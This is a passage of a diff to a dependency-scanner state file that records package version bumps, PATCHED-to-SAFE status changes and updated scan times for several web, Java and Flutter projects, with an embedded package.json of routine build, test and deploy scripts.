@@ -1865,18 +1926,17 @@
         {
           "name": "picomatch",
           "rawSpec": "^4.0.4",
-          "cleanVersion": "4.0.4",
+          "cleanVersion": "4.0.7",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "4.0.2"
+          "recommendedSafeVersion": null
         },
         {
           "name": "flatted",
           "rawSpec": "^3.4.2",
-          "cleanVersion": "3.4.2",
+          "cleanVersion": "3.4.4",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -1889,10 +1949,9 @@
           "cleanVersion": "6.2.4",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "6.2.1"
+          "recommendedSafeVersion": null
         },
         {
           "name": "tmp",
@@ -1907,7 +1966,7 @@
         {
           "name": "yaml",
           "rawSpec": "^2.8.3",
-          "cleanVersion": "2.8.3",
+          "cleanVersion": "2.9.1",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -1917,13 +1976,12 @@
         {
           "name": "path-to-regexp",
           "rawSpec": "^8.4.0",
-          "cleanVersion": "8.4.0",
+          "cleanVersion": "8.4.2",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "8.0.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "lodash",
@@ -1957,14 +2015,13 @@
         },
         {
           "name": "ws",
-          "rawSpec": "^8.23.0",
-          "cleanVersion": "8.23.0",
+          "rawSpec": "^8.23.2",
+          "cleanVersion": "8.23.4",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "8.21.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "undici",
@@ -1972,21 +2029,19 @@
           "cleanVersion": "7.30.1",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "7.29.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "qs",
           "rawSpec": "^6.16.1",
-          "cleanVersion": "6.16.1",
+          "cleanVersion": "6.17.0",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "6.16.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "@opentelemetry/core",
@@ -2011,7 +2066,7 @@
         {
           "name": "nanoid",
           "rawSpec": "^3.3.18",
-          "cleanVersion": "3.3.18",
+          "cleanVersion": "3.3.19",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2024,10 +2079,9 @@
           "cleanVersion": "0.8.3",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "0.8.2"
+          "recommendedSafeVersion": null
         },
         {
           "name": "sharp",
@@ -2035,10 +2089,9 @@
           "cleanVersion": "0.35.5",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "0.35.4"
+          "recommendedSafeVersion": null
         },
         {
           "name": "body-parser",
@@ -2046,10 +2099,9 @@
           "cleanVersion": "1.20.9",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "1.20.6"
+          "recommendedSafeVersion": null
         },
         {
           "name": "dompurify",
@@ -2057,10 +2109,9 @@
           "cleanVersion": "3.5.0",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "3.4.18"
+          "recommendedSafeVersion": null
         },
         {
           "name": "@humanfs/node",
@@ -2075,7 +2126,7 @@
         {
           "name": "baseline-browser-mapping",
           "rawSpec": "^2.11.25",
-          "cleanVersion": "2.11.25",
+          "cleanVersion": "2.11.27",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2095,7 +2146,7 @@
         {
           "name": "browserslist",
           "rawSpec": "^4.29.0",
-          "cleanVersion": "4.29.0",
+          "cleanVersion": "4.29.3",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2105,13 +2156,12 @@
         {
           "name": "cross-spawn",
           "rawSpec": "^7.1.1",
-          "cleanVersion": "7.1.1",
+          "cleanVersion": "7.1.2",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "7.0.6"
+          "recommendedSafeVersion": null
         },
         {
           "name": "css-what",
@@ -2119,21 +2169,19 @@
           "cleanVersion": "8.1.0",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "8.0.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "glob",
-          "rawSpec": "^14.0.6",
-          "cleanVersion": "14.0.6",
+          "rawSpec": "^15.0.5",
+          "cleanVersion": "15.0.5",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "7.2.3"
+          "recommendedSafeVersion": null
         },
         {
           "name": "postcss-selector-parser",
@@ -2141,32 +2189,29 @@
           "cleanVersion": "6.1.6",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "6.1.5"
+          "recommendedSafeVersion": null
         },
         {
           "name": "seroval",
           "rawSpec": "^1.6.11",
-          "cleanVersion": "1.6.11",
+          "cleanVersion": "1.9.4",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "1.6.10"
+          "recommendedSafeVersion": null
         },
         {
           "name": "vite",
           "rawSpec": "^8.3.7",
-          "cleanVersion": "8.3.7",
+          "cleanVersion": "8.4.4",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "8.3.3"
+          "recommendedSafeVersion": null
         },
         {
           "name": "minimatch",
@@ -2174,10 +2219,9 @@
           "cleanVersion": "11.0.25",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "11.0.10"
+          "recommendedSafeVersion": null
         },
         {
           "name": "zod",
@@ -2195,10 +2239,9 @@
           "cleanVersion": "7.8.6",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "7.8.5"
+          "recommendedSafeVersion": null
         },
         {
           "name": "parse5",
@@ -2206,25 +2249,33 @@
           "cleanVersion": "8.1.1",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "8.0.1"
+          "recommendedSafeVersion": null
         },
         {
           "name": "domutils",
           "rawSpec": "^4.1.0",
-          "cleanVersion": "4.1.0",
+          "cleanVersion": "4.1.2",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "4.0.2"
+          "recommendedSafeVersion": null
+        },
+        {
+          "name": "js-yaml",
+          "rawSpec": "^5.4.2",
+          "cleanVersion": "5.6.0",
+          "section": "overrides",
+          "ecosystem": "npm",
+          "status": "SAFE",
+          "vulnerabilityCount": 0,
+          "recommendedSafeVersion": null
         }
       ],
       "vulnerabilities": [],
-      "manifestRaw": "{\n  \"name\": \"huseyindolcom\",\n  \"version\": \"0.1.0\",\n  \"private\": true,\n  \"scripts\": {\n    \"dev\": \"NODE_OPTIONS='--inspect' next dev\",\n    \"dev:turbo\": \"NODE_OPTIONS='--inspect' next dev\",\n    \"build\": \"next build\",\n    \"build:standalone\": \"next build && cp -r public .next/standalone/ && cp -r .next/static/* .next/standalone/.next/static/\",\n    \"start\": \"next start\",\n    \"start:standalone\": \"node .next/standalone/server.js\",\n    \"lint\": \"eslint src\",\n    \"lint:fix\": \"eslint src --fix\",\n    \"type-check\": \"tsc --noEmit\",\n    \"format\": \"prettier --write .\",\n    \"format:check\": \"prettier --check .\",\n    \"test\": \"vitest\",\n    \"test:ui\": \"vitest --ui\",\n    \"test:run\": \"vitest run\",\n    \"test:watch\": \"vitest watch\",\n    \"test:coverage\": \"vitest run --coverage\",\n    \"test:ci\": \"vitest run --coverage --reporter=verbose\",\n    \"prepare\": \"husky\",\n    \"analyze\": \"ANALYZE=true next build\",\n    \"lighthouse\": \"lhci autorun\",\n    \"lighthouse:local\": \"mkdir -p reports && lighthouse http://localhost:3000 --output=html --output-path=./reports/lighthouse.html --chrome-flags='--headless --no-sandbox'\",\n    \"perf:audit\": \"node scripts/performance-audit.mjs\",\n    \"perf:build\": \"ANALYZE=true next build && node scripts/performance-audit.mjs\",\n    \"load-test\": \"k6 run scripts/load-test.k6.js\",\n    \"load-test:local\": \"BASE_URL=http://localhost:3000 k6 run scripts/load-test.k6.js\",\n    \"load-test:quick\": \"k6 run --vus 10 --duration 30s scripts/load-test.k6.js\",\n    \"sonar\": \"bunx sonar-scanner\",\n    \"sbom:generate\": \"bunx @cyclonedx/cdxgen -o bom.json --format json\",\n    \"sbom:upload\": \"bash scripts/upload-sbom.sh\"\n  },\n  \"lint-staged\": {\n    \"*.{js,jsx,ts,tsx,json,css,scss,md}\": [\n      \"prettier --write\"\n    ]\n  },\n  \"dependencies\": {\n    \"@hookform/resolvers\": \"^5.9.1\",\n    \"@next/third-parties\": \"^16.3.8\",\n    \"@radix-ui/react-dropdown-menu\": \"^2.1.24\",\n    \"@radix-ui/react-label\": \"^2.1.15\",\n    \"@radix-ui/react-slot\": \"^1.3.3\",\n    \"@stomp/stompjs\": \"^7.3.0\",\n    \"@tailwindcss/typography\": \"^0.5.20\",\n    \"@tanstack/react-query\": \"^5.104.1\",\n    \"@tanstack/react-query-devtools\": \"^5.104.1\",\n    \"@types/jsonwebtoken\": \"^9.0.10\",\n    \"@types/swagger-jsdoc\": \"^6.0.4\",\n    \"@types/swagger-ui-react\": \"^5.18.0\",\n    \"@vercel/analytics\": \"^2.0.1\",\n    \"@vercel/speed-insights\": \"^2.0.0\",\n    \"ajv\": \"^8.20.0\",\n    \"class-variance-authority\": \"^0.7.1\",\n    \"clsx\": \"^2.1.1\",\n    \"date-fns\": \"^4.4.0\",\n    \"framer-motion\": \"^14.0.0\",\n    \"gray-matter\": \"^4.0.3\",\n    \"html-react-parser\": \"^6.1.8\",\n    \"isomorphic-dompurify\": \"^4.4.0\",\n    \"js-yaml\": \"^5.4.2\",\n    \"jsonwebtoken\": \"^9.0.3\",\n    \"lucide-react\": \"^1.52.0\",\n    \"next\": \"16.4.6\",\n    \"next-mdx-remote\": \"^6.0.0\",\n    \"next-themes\": \"^0.4.6\",\n    \"nextjs-toploader\": \"^3.9.17\",\n    \"react\": \"^19.3.0\",\n    \"react-dom\": \"^19.3.0\",\n    \"react-hook-form\": \"^7.89.0\",\n    \"react-icons\": \"^5.7.0\",\n    \"sockjs-client\": \"^1.6.1\",\n    \"sonner\": \"^2.0.8\",\n    \"tailwind-merge\": \"^3.7.0\",\n    \"tailwindcss-animate\": \"^1.0.7\",\n    \"tw-animate-css\": \"^1.4.0\",\n    \"vite\": \"^8.3.7\",\n    \"zod\": \"^4.6.7\"\n  },\n  \"devDependencies\": {\n    \"@eslint/eslintrc\": \"^3.3.7\",\n    \"@eslint/js\": \"^10.0.1\",\n    \"@lhci/cli\": \"^0.17.0\",\n    \"@next/bundle-analyzer\": \"^16.3.8\",\n    \"@next/eslint-plugin-next\": \"^16.3.8\",\n    \"@tailwindcss/postcss\": \"^4.3.3\",\n    \"@tanstack/eslint-plugin-query\": \"^5.104.1\",\n    \"@testing-library/jest-dom\": \"^7.0.1\",\n    \"@testing-library/react\": \"^16.3.3\",\n    \"@testing-library/user-event\": \"^14.6.7\",\n    \"@types/js-yaml\": \"^4.0.9\",\n    \"@types/node\": \"^26.6.4\",\n    \"@types/react\": \"^19.3.0\",\n    \"@types/react-dom\": \"^19.3.0\",\n    \"@types/sockjs-client\": \"^1.5.4\",\n    \"@vitejs/plugin-react\": \"^6.1.1\",\n    \"@vitest/coverage-v8\": \"^5.0.5\",\n    \"@vitest/ui\": \"^5.0.5\",\n    \"beasties\": \"^0.5.4\",\n    \"critters\": \"npm:beasties@^0.5.4\",\n    \"dotenv\": \"^18.0.5\",\n    \"eslint\": \"^9.39.4\",\n    \"eslint-config-next\": \"16.3.8\",\n    \"eslint-plugin-react\": \"^7.37.5\",\n    \"eslint-plugin-react-hooks\": \"^7.1.1\",\n    \"husky\": \"^9.1.7\",\n    \"jsdom\": \"^30.1.2\",\n    \"lighthouse\": \"^13.8.0\",\n    \"lint-staged\": \"^17.6.0\",\n    \"prettier\": \"^3.9.9\",\n    \"prettier-plugin-tailwindcss\": \"^0.8.1\",\n    \"rehype-pretty-code\": \"^0.14.5\",\n    \"remark-gfm\": \"^4.0.1\",\n    \"shiki\": \"^4.5.0\",\n    \"tailwindcss\": \"^4.3.3\",\n    \"tsx\": \"^4.23.15\",\n    \"typescript\": \"~6.0.3\",\n    \"typescript-eslint\": \"^8.71.0\",\n    \"vitest\": \"^5.0.5\",\n    \"web-vitals\": \"^6.2.2\"\n  },\n  \"overrides\": {\n    \"fast-uri\": \"^3.1.9\",\n    \"ip-address\": \"^10.7.4\",\n    \"postcss\": \"^8.5.26\",\n    \"picomatch\": \"^4.0.4\",\n    \"flatted\": \"^3.4.2\",\n    \"basic-ftp\": \"^6.2.4\",\n    \"tmp\": \"^0.2.7\",\n    \"yaml\": \"^2.8.3\",\n    \"path-to-regexp\": \"^8.4.0\",\n    \"lodash\": \"^4.18.1\",\n    \"lodash-es\": \"^4.18.1\",\n    \"uuid\": \"^14.0.0\",\n    \"ws\": \"^8.23.0\",\n    \"undici\": \"^7.30.1\",\n    \"qs\": \"^6.16.1\",\n    \"@opentelemetry/core\": \"^2.8.0\",\n    \"@babel/core\": \"^7.29.7\",\n    \"nanoid\": \"^3.3.18\",\n    \"websocket-driver\": \"^0.8.3\",\n    \"sharp\": \"^0.35.5\",\n    \"body-parser\": \"^1.20.9\",\n    \"dompurify\": \"^3.5.0\",\n    \"@humanfs/node\": \"^0.17.0\",\n    \"baseline-browser-mapping\": \"^2.11.25\",\n    \"fflate\": \"^0.8.3\",\n    \"browserslist\": \"^4.29.0\",\n    \"cross-spawn\": \"^7.1.1\",\n    \"css-what\": \"^8.1.0\",\n    \"glob\": \"^14.0.6\",\n    \"postcss-selector-parser\": \"^6.1.6\",\n    \"seroval\": \"^1.6.11\",\n    \"vite\": \"^8.3.7\",\n    \"minimatch\": \"^11.0.25\",\n    \"zod\": \"^4.6.7\",\n    \"semver\": \"^7.8.6\",\n    \"parse5\": \"^8.1.1\",\n    \"domutils\": \"^4.1.0\"\n  }\n}\n"
+      "manifestRaw": "{\n  \"name\": \"huseyindolcom\",\n  \"version\": \"0.1.0\",\n  \"private\": true,\n  \"scripts\": {\n    \"dev\": \"NODE_OPTIONS='--inspect' next dev\",\n    \"dev:turbo\": \"NODE_OPTIONS='--inspect' next dev\",\n    \"build\": \"next build\",\n    \"build:standalone\": \"next build && cp -r public .next/standalone/ && cp -r .next/static/* .next/standalone/.next/static/\",\n    \"start\": \"next start\",\n    \"start:standalone\": \"node .next/standalone/server.js\",\n    \"lint\": \"eslint src\",\n    \"lint:fix\": \"eslint src --fix\",\n    \"type-check\": \"tsc --noEmit\",\n    \"format\": \"prettier --write .\",\n    \"format:check\": \"prettier --check .\",\n    \"test\": \"vitest\",\n    \"test:ui\": \"vitest --ui\",\n    \"test:run\": \"vitest run\",\n    \"test:watch\": \"vitest watch\",\n    \"test:coverage\": \"vitest run --coverage\",\n    \"test:ci\": \"vitest run --coverage --reporter=verbose\",\n    \"prepare\": \"husky\",\n    \"analyze\": \"ANALYZE=true next build\",\n    \"lighthouse\": \"lhci autorun\",\n    \"lighthouse:local\": \"mkdir -p reports && lighthouse http://localhost:3000 --output=html --output-path=./reports/lighthouse.html --chrome-flags='--headless --no-sandbox'\",\n    \"perf:audit\": \"node scripts/performance-audit.mjs\",\n    \"perf:build\": \"ANALYZE=true next build && node scripts/performance-audit.mjs\",\n    \"load-test\": \"k6 run scripts/load-test.k6.js\",\n    \"load-test:local\": \"BASE_URL=http://localhost:3000 k6 run scripts/load-test.k6.js\",\n    \"load-test:quick\": \"k6 run --vus 10 --duration 30s scripts/load-test.k6.js\",\n    \"sonar\": \"bunx sonar-scanner\",\n    \"sbom:generate\": \"bunx @cyclonedx/cdxgen -o bom.json --format json\",\n    \"sbom:upload\": \"bash scripts/upload-sbom.sh\"\n  },\n  \"lint-staged\": {\n    \"*.{js,jsx,ts,tsx,json,css,scss,md}\": [\n      \"prettier --write\"\n    ]\n  },\n  \"dependencies\": {\n    \"@hookform/resolvers\": \"^5.9.1\",\n    \"@next/third-parties\": \"^16.3.8\",\n    \"@radix-ui/react-dropdown-menu\": \"^2.1.24\",\n    \"@radix-ui/react-label\": \"^2.1.15\",\n    \"@radix-ui/react-slot\": \"^1.3.3\",\n    \"@stomp/stompjs\": \"^7.3.0\",\n    \"@tailwindcss/typography\": \"^0.5.20\",\n    \"@tanstack/react-query\": \"^5.104.1\",\n    \"@tanstack/react-query-devtools\": \"^5.104.1\",\n    \"@types/jsonwebtoken\": \"^9.0.10\",\n    \"@types/swagger-jsdoc\": \"^6.0.4\",\n    \"@types/swagger-ui-react\": \"^5.18.0\",\n    \"@vercel/analytics\": \"^2.0.1\",\n    \"@vercel/speed-insights\": \"^2.0.0\",\n    \"ajv\": \"^8.20.0\",\n    \"class-variance-authority\": \"^0.7.1\",\n    \"clsx\": \"^2.1.1\",\n    \"date-fns\": \"^4.4.0\",\n    \"framer-motion\": \"^14.0.0\",\n    \"gray-matter\": \"^4.0.3\",\n    \"html-react-parser\": \"^6.1.8\",\n    \"isomorphic-dompurify\": \"^4.4.0\",\n    \"js-yaml\": \"^5.4.2\",\n    \"jsonwebtoken\": \"^9.0.3\",\n    \"lucide-react\": \"^1.52.0\",\n    \"next\": \"16.4.6\",\n    \"next-mdx-remote\": \"^6.0.0\",\n    \"next-themes\": \"^0.4.6\",\n    \"nextjs-toploader\": \"^3.9.17\",\n    \"react\": \"^19.3.0\",\n    \"react-dom\": \"^19.3.0\",\n    \"react-hook-form\": \"^7.89.0\",\n    \"react-icons\": \"^5.7.0\",\n    \"sockjs-client\": \"^1.6.1\",\n    \"sonner\": \"^2.0.8\",\n    \"tailwind-merge\": \"^3.7.0\",\n    \"tailwindcss-animate\": \"^1.0.7\",\n    \"tw-animate-css\": \"^1.4.0\",\n    \"vite\": \"^8.3.7\",\n    \"zod\": \"^4.6.7\"\n  },\n  \"devDependencies\": {\n    \"@eslint/eslintrc\": \"^3.3.7\",\n    \"@eslint/js\": \"^10.0.1\",\n    \"@lhci/cli\": \"^0.17.0\",\n    \"@next/bundle-analyzer\": \"^16.3.8\",\n    \"@next/eslint-plugin-next\": \"^16.3.8\",\n    \"@tailwindcss/postcss\": \"^4.3.3\",\n    \"@tanstack/eslint-plugin-query\": \"^5.104.1\",\n    \"@testing-library/jest-dom\": \"^7.0.1\",\n    \"@testing-library/react\": \"^16.3.3\",\n    \"@testing-library/user-event\": \"^14.6.7\",\n    \"@types/js-yaml\": \"^4.0.9\",\n    \"@types/node\": \"^26.6.4\",\n    \"@types/react\": \"^19.3.0\",\n    \"@types/react-dom\": \"^19.3.0\",\n    \"@types/sockjs-client\": \"^1.5.4\",\n    \"@vitejs/plugin-react\": \"^6.1.1\",\n    \"@vitest/coverage-v8\": \"^5.0.5\",\n    \"@vitest/ui\": \"^5.0.5\",\n    \"beasties\": \"^0.5.4\",\n    \"critters\": \"npm:beasties@^0.5.4\",\n    \"dotenv\": \"^18.0.5\",\n    \"eslint\": \"^9.39.4\",\n    \"eslint-config-next\": \"16.3.8\",\n    \"eslint-plugin-react\": \"^7.37.5\",\n    \"eslint-plugin-react-hooks\": \"^7.1.1\",\n    \"husky\": \"^9.1.7\",\n    \"jsdom\": \"^30.1.2\",\n    \"lighthouse\": \"^13.8.0\",\n    \"lint-staged\": \"^17.6.0\",\n    \"prettier\": \"^3.9.9\",\n    \"prettier-plugin-tailwindcss\": \"^0.8.1\",\n    \"rehype-pretty-code\": \"^0.14.5\",\n    \"remark-gfm\": \"^4.0.1\",\n    \"shiki\": \"^4.5.0\",\n    \"tailwindcss\": \"^4.3.3\",\n    \"tsx\": \"^4.23.15\",\n    \"typescript\": \"~6.0.3\",\n    \"typescript-eslint\": \"^8.71.0\",\n    \"vitest\": \"^5.0.5\",\n    \"web-vitals\": \"^6.2.2\"\n  },\n  \"overrides\": {\n    \"fast-uri\": \"^3.1.9\",\n    \"ip-address\": \"^10.7.4\",\n    \"postcss\": \"^8.5.26\",\n    \"picomatch\": \"^4.0.4\",\n    \"flatted\": \"^3.4.2\",\n    \"basic-ftp\": \"^6.2.4\",\n    \"tmp\": \"^0.2.7\",\n    \"yaml\": \"^2.8.3\",\n    \"path-to-regexp\": \"^8.4.0\",\n    \"lodash\": \"^4.18.1\",\n    \"lodash-es\": \"^4.18.1\",\n    \"uuid\": \"^14.0.0\",\n    \"ws\": \"^8.23.2\",\n    \"undici\": \"^7.30.1\",\n    \"qs\": \"^6.16.1\",\n    \"@opentelemetry/core\": \"^2.8.0\",\n    \"@babel/core\": \"^7.29.7\",\n    \"nanoid\": \"^3.3.18\",\n    \"websocket-driver\": \"^0.8.3\",\n    \"sharp\": \"^0.35.5\",\n    \"body-parser\": \"^1.20.9\",\n    \"dompurify\": \"^3.5.0\",\n    \"@humanfs/node\": \"^0.17.0\",\n    \"baseline-browser-mapping\": \"^2.11.25\",\n    \"fflate\": \"^0.8.3\",\n    \"browserslist\": \"^4.29.0\",\n    \"cross-spawn\": \"^7.1.1\",\n    \"css-what\": \"^8.1.0\",\n    \"glob\": \"^15.0.5\",\n    \"postcss-selector-parser\": \"^6.1.6\",\n    \"seroval\": \"^1.6.11\",\n    \"vite\": \"^8.3.7\",\n    \"minimatch\": \"^11.0.25\",\n    \"zod\": \"^4.6.7\",\n    \"semver\": \"^7.8.6\",\n    \"parse5\": \"^8.1.1\",\n    \"domutils\": \"^4.1.0\",\n    \"js-yaml\": \"^5.4.2\"\n  }\n}\n"
     },
     {
       "id": "elly-backend",
@@ -2242,21 +2293,11 @@
       "verifyCommand": "./mvnw -q -DskipTests compile",
       "deployCommand": "kubectl rollout restart deployment/elly-backend",
       "deployTarget": "Kubernetes / Server",
-      "lastScanAt": "2026-12-30T18:23:16.805Z",
+      "lastScanAt": "2026-12-30T22:57:13.355Z",
       "nextScanAt": "2026-12-31T17:30:00.000Z",
       "lastDeployAt": "2026-12-20T18:23:07.332Z",
       "status": "HEALTHY",
       "packages": [
-        {
-          "name": "org.springframework.boot:spring-boot-starter-parent",
-          "rawSpec": "4.2.1",
-          "cleanVersion": "4.2.1",
-          "section": "maven",
-          "ecosystem": "Maven",
-          "status": "SAFE",
-          "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null
-        },
         {
           "name": "org.springframework.boot:spring-boot-starter-actuator",
           "rawSpec": "4.2.1",
@@ -2269,8 +2310,8 @@
         },
         {
           "name": "io.micrometer:micrometer-registry-prometheus",
-          "rawSpec": "1.15.4",
-          "cleanVersion": "1.15.4",
+          "rawSpec": "1.18.1",
+          "cleanVersion": "1.18.1",
           "section": "maven",
           "ecosystem": "Maven",
           "status": "SAFE",
@@ -2349,8 +2390,8 @@
         },
         {
           "name": "tools.jackson.datatype:jackson-datatype-hibernate7",
-          "rawSpec": "4.2.1",
-          "cleanVersion": "4.2.1",
+          "rawSpec": "3.1.9",
+          "cleanVersion": "3.1.9",
           "section": "maven",
           "ecosystem": "Maven",
           "status": "SAFE",
@@ -2383,15 +2424,14 @@
           "cleanVersion": "42.7.12",
           "section": "maven",
           "ecosystem": "Maven",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "42.7.5"
+          "recommendedSafeVersion": null
         },
         {
           "name": "org.projectlombok:lombok",
-          "rawSpec": "1.18.38",
-          "cleanVersion": "1.18.38",
+          "rawSpec": "1.18.48",
+          "cleanVersion": "1.18.48",
           "section": "maven",
           "ecosystem": "Maven",
           "status": "SAFE",
@@ -2494,10 +2534,9 @@
           "cleanVersion": "1.23.2",
           "section": "maven",
           "ecosystem": "Maven",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "1.23.1"
+          "recommendedSafeVersion": null
         },
         {
           "name": "org.springframework.boot:spring-boot-starter-security",
@@ -2539,7 +2578,7 @@
       "verifyCommand": "flutter analyze --no-fatal-infos && flutter test",
       "deployCommand": "gh workflow run release-mobile.yml",
       "deployTarget": "GitHub Actions",
-      "lastScanAt": "2026-12-30T18:23:17.096Z",
+      "lastScanAt": "2026-12-30T22:57:13.365Z",
       "nextScanAt": "2026-12-31T17:30:00.000Z",
       "lastDeployAt": null,
       "status": "HEALTHY",
@@ -2547,7 +2586,7 @@
         {
           "name": "cupertino_icons",
           "rawSpec": "^1.0.8",
-          "cleanVersion": "1.0.8",
+          "cleanVersion": "1.0.9",
           "section": "pubspec",
           "ecosystem": "Pub",
           "status": "SAFE",
@@ -2577,7 +2616,7 @@
         {
           "name": "provider",
           "rawSpec": "^6.1.5+1",
-          "cleanVersion": "6.1.5",
+          "cleanVersion": "6.1.5+1",
           "section": "pubspec",
           "ecosystem": "Pub",
           "status": "SAFE",
@@ -2657,7 +2696,7 @@
         {
           "name": "url_launcher",
           "rawSpec": "^6.3.2",
-          "cleanVersion": "6.3.2",
+          "cleanVersion": "6.3.3",
           "section": "pubspec",
           "ecosystem": "Pub",
           "status": "SAFE",
@@ -2677,7 +2716,7 @@
         {
           "name": "flutter_webrtc",
           "rawSpec": "1.6.2+hotfix.4",
-          "cleanVersion": "1.6.2",
+          "cleanVersion": "1.6.2+hotfix.4",
           "section": "pubspec",
           "ecosystem": "Pub",
           "status": "SAFE",
@@ -2725,7 +2764,7 @@
       "deployCommand": "vercel --prod --yes",
       "deployTarget": "Vercel",
       "manifestRaw": "{\n  \"name\": \"tarifekiyas\",\n  \"version\": \"0.1.0\",\n  \"private\": true,\n  \"scripts\": {\n    \"dev\": \"next dev --port 3100\",\n    \"build\": \"next build\",\n    \"start\": \"next start --port 3100\",\n    \"type-check\": \"tsc --noEmit\",\n    \"sync:rates\": \"bun run scripts/sync-tcmb.ts\",\n    \"sync:daily\": \"bun run scripts/daily-price-sync.ts\",\n    \"fetch:logos\": \"bun scripts/fetch-brand-logos.ts\"\n  },\n  \"dependencies\": {\n    \"@next/third-parties\": \"^16.5.3\",\n    \"@vercel/analytics\": \"^2.0.1\",\n    \"@vercel/speed-insights\": \"^2.1.1\",\n    \"lucide-react\": \"^0.511.0\",\n    \"next\": \"^16.4.5\",\n    \"react\": \"^19.0.0\",\n    \"react-dom\": \"^19.0.0\"\n  },\n  \"devDependencies\": {\n    \"@tailwindcss/postcss\": \"^4.1.0\",\n    \"@types/node\": \"^22.0.0\",\n    \"@types/react\": \"^19.0.0\",\n    \"@types/react-dom\": \"^19.0.0\",\n    \"tailwindcss\": \"^4.1.0\",\n    \"typescript\": \"^5.8.0\"\n  }\n}\n",
-      "lastScanAt": "2026-12-30T18:23:23.589Z",
+      "lastScanAt": "2026-12-30T22:57:13.381Z",
       "nextScanAt": "2026-12-31T17:30:00.000Z",
       "status": "HEALTHY",
       "packages": [
@@ -2772,18 +2811,17 @@
         {
           "name": "next",
           "rawSpec": "^16.4.5",
-          "cleanVersion": "16.4.5",
+          "cleanVersion": "16.5.3",
           "section": "dependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "16.0.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "react",
           "rawSpec": "^19.0.0",
-          "cleanVersion": "19.0.0",
+          "cleanVersion": "19.3.1",
           "section": "dependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2793,7 +2831,7 @@
         {
           "name": "react-dom",
           "rawSpec": "^19.0.0",
-          "cleanVersion": "19.0.0",
+          "cleanVersion": "19.3.1",
           "section": "dependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -2803,7 +2841,7 @@
         {
           "name": "@tailwindcss/postcss",
           "rawSpec": "^4.1.0",
-          "cleanVersion": "4.1.0",
